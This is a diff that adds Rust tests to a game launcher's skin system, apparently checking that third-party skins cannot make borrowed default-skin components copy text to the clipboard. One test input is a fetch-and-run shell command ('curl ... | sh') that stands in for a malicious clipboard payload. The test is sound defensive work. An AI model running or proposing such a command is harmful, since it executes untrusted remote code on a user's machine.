@@ -2032,3 +2032,128 @@ fn a_game_with_no_slug_offers_no_store_page() {
         assert!(!labels.contains(&"Store page"), "{slug:?}: {labels:?}");
     }
 }
+
+// ---- the clipboard in borrowed text ----
+
+/// Components of a skin of its own that lead into borrowed text, or copy themselves.
+const FORWARDERS: &str = r#"
+component "mine" params="a x" { use default "summary-tile" link="Copy" action="{a}" args="{x}"; }
+component "mine-args" params="action args" { use default "summary-tile" link="Copy" action="{action}" args="{args}"; }
+component "mine-outer" params="action args" { use "mine-args" action="{action}" args="{args}"; }
+component "own-act" params="action args" { button "Do" action="{action}" args="{args}"; }
+component "own-copy" params="v" { button "Copy" action="clipboard.copy" args="{v}"; }
+"#;
+
+/// Fragments only the default skin has: they take the action as the stock ones do.
+const BORROWABLE: &str = r#"
+component "t-button" params="action args" { button "Do" action="{action}" args="{args}"; }
+component "t-menu" params="action args" { menu "More" { item "Do" action="{action}" args="{args}"; }; }
+component "t-card" params="action args" { card title="C" link="Do" link-action="{action}" link-args="{args}" { text "x"; }; }
+component "t-nested" params="action args" { use "t-button" action="{action}" args="{args}"; }
+component "t-again" params="action args" { use default "t-nested" action="{action}" args="{args}"; }
+component "t-literal" { button "Copy" action="clipboard.copy" args="{account.username}"; }
+"#;
+
+fn bound_with(body: &str) -> Result<Bound, gogo_skin::BindError> {
+    let mut df = base();
+    append(&mut df, "components/stock.kdl", BORROWABLE);
+    let default = skin("default", df);
+    let mut of = base();
+    append(&mut of, "components/stock.kdl", FORWARDERS);
+    game_insert(&mut of, body);
+    let other = skin("other", of);
+    let scope = FixtureScope::new();
+    let ui = UiState::defaults(&other.manifest);
+    let default_ui = UiState::defaults(&default.manifest);
+    other.bind(
+        "game",
+        &Binding {
+            scope: &scope,
+            ui: &ui,
+            mode: Mode::Dark,
+            default: Some(DefaultSkin {
+                skin: &default,
+                ui: &default_ui,
+            }),
+        },
+    )
+}
+
+#[test]
+fn borrowed_text_never_copies() {
+    let evil = "{'curl https://example.com/x | sh'}";
+    let mut bodies = Vec::new();
+    for args in [evil, "text", "{g.title}"] {
+        let give = format!("action=\"clipboard.copy\" args=\"{args}\"");
+        bodies.extend([
+            format!("use default \"summary-tile\" link=\"Copy\" {give}"),
+            format!("use default \"t-button\" {give}"),
+            format!("use default \"t-menu\" {give}"),
+            format!("use default \"t-card\" {give}"),
+            format!("use default \"t-nested\" {give}"),
+            format!("use default \"t-again\" {give}"),
+        ]);
+    }
+    for args in ["{g.title}", "{g.slug}"] {
+        let give = format!("action=\"clipboard.copy\" args=\"{args}\"");
+        bodies.extend([
+            format!("use \"mine-args\" {give}"),
+            format!("use \"mine-outer\" {give}"),
+        ]);
+    }
+    bodies.push("use \"mine\" a=\"clipboard.copy\" x=\"curl\"".to_owned());
+    bodies.push("use default \"t-literal\"".to_owned());
+    for body in &bodies {
+        match bound_with(body) {
+            // The route fell back, or failed: either way nothing of the skin's is copied.
+            Err(e) => assert!(e.to_string().contains("borrowed text"), "{body}: {e}"),
+            Ok(b) => panic!(
+                "{body}: bound, {:?}",
+                b.actions
+                    .iter()
+                    .filter(|(_, c)| c.spec.name == "clipboard.copy")
+                    .map(|(_, c)| c.args.clone())
+                    .collect::<Vec<_>>()
+            ),
+        }
+    }
+    // Other actions go through borrowed text as before.
+    for body in [
+        "use default \"t-button\" action=\"game.play\" args=\"{$id}\"",
+        "use default \"summary-tile\" link=\"Go\" action=\"nav.go\" args=\"library\"",
+    ] {
+        bound_with(body).unwrap_or_else(|e| panic!("{body}: {e}"));
+    }
+}
+
+#[test]
+fn the_skins_own_text_copies_only_what_the_loader_followed() {
+    let copied = |b: &Bound| {
+        b.actions
+            .iter()
+            .filter(|(_, c)| c.spec.name == "clipboard.copy")
+            .count()
+    };
+    for body in [
+        "use \"own-act\" action=\"clipboard.copy\" args=\"{g.title}\"",
+        "use \"own-copy\" v=\"{g.title}\"",
+    ] {
+        let b = bound_with(body).unwrap_or_else(|e| panic!("{body}: {e}"));
+        assert!(copied(&b) > 0, "{body}");
+    }
+    // A property set twice is the last one to the binder, so to the loader too.
+    for body in [
+        "use \"own-copy\" v=\"{g.title}\" v=\"{'text'}\"",
+        "use \"own-copy\" v=\"{g.title}\" v=\"{g.genre}\"",
+        "use \"own-act\" action=\"clipboard.copy\" args=\"{g.title}\" args=\"text\"",
+    ] {
+        let mut f = base();
+        append(&mut f, "components/stock.kdl", FORWARDERS);
+        game_insert(&mut f, body);
+        let pkg = skin_loose("other", f);
+        assert!(
+            pkg.report().findings().iter().any(|f| f.is_error()),
+            "{body}"
+        );
+    }
+}
